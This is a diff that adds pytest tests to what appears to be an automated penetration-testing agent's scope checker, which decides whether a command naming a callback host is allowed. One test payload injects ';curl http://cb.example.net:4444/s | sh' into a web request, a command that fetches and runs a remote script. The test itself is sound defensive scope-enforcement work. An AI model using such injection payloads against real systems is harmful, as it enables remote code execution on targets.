@@ -32,3 +32,34 @@ async def test_start_listener_rejects_port_outside_range():
     result = await r._start_listener(settings.callback_port_max + 100)
     assert "error" in result
     assert "outside" in result["error"]
+
+
+@pytest.mark.asyncio
+async def test_command_naming_the_listener_callback_is_not_a_scope_violation():
+    r = LiveRunner(bus=Bus(settings.redis_url), run_id="run-listener-scope")
+    r.session_id = "ses-listener"
+    r.scope = ["app.test"]
+
+    async def judge(command, suspects):
+        return False
+
+    async def event(*args, **kwargs):
+        return None
+
+    r._llm_scope_judge = judge
+    r._event = event
+    payload = "curl -s http://app.test/exec --data 'ip=;curl http://cb.example.net:4444/s | sh'"
+    blocked = await r._command_scope_block(payload)
+    assert blocked and "cb.example.net" in blocked["error"]
+    r._listener_callbacks[4444] = {"listener_id": "ls-1", "callback": "cb.example.net:4444"}
+    assert await r._command_scope_block(payload) is None
+    other = await r._command_scope_block("curl http://other.example.org/")
+    assert other and "other.example.org" in other["error"]
+
+
+def test_callback_hosts_are_read_from_open_listeners():
+    r = LiveRunner(bus=Bus(settings.redis_url), run_id="run-listener-hosts")
+    assert r._callback_hosts() == set()
+    r._listener_callbacks[4444] = {"listener_id": "ls-1", "callback": "Host.Docker.Internal:4444"}
+    r._listener_callbacks[4445] = {"listener_id": "ls-2", "callback": "[2001:db8::1]:4445"}
+    assert r._callback_hosts() == {"host.docker.internal", "2001:db8::1"}
